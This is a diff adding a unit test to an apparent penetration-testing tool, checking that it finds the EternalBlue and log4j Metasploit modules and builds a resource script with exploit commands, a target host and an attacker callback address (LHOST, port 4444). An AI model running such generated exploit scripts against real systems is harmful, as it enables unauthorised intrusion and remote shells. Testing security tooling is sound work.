@@ -80,3 +80,31 @@ def test_poc_generator_and_verifier_dispatch():
     assert "id: netspecter-" in poc.nuclei_template
     assert "### Vulnerability Reproduction Guide" in poc.markdown_reproduction
 
+
+def test_metasploit_matcher_and_script_generator():
+    from netspecter.exploit.metasploit import MsfMatcher, MsfResourceScriptGenerator
+
+    # 1. Match by CVE
+    eb_matches = MsfMatcher.find_by_cve("CVE-2017-0144")
+    assert len(eb_matches) >= 1
+    assert any("eternalblue" in m.fullname for m in eb_matches)
+
+    # 2. Match by keyword
+    log4j_matches = MsfMatcher.search("log4j")
+    assert len(log4j_matches) >= 1
+    assert any("log4j_header_injection" in m.fullname for m in log4j_matches)
+
+    # 3. Generate resource script
+    script = MsfResourceScriptGenerator.generate_script(
+        module=eb_matches[0],
+        target_host="192.168.1.50",
+        target_port=445,
+        lhost="10.10.14.5",
+        lport=4444,
+    )
+    assert "use exploit/windows/smb/ms17_010_eternalblue" in script
+    assert "set RHOSTS 192.168.1.50" in script
+    assert "set LHOST 10.10.14.5" in script
+    assert "exploit -j -z" in script
+
+
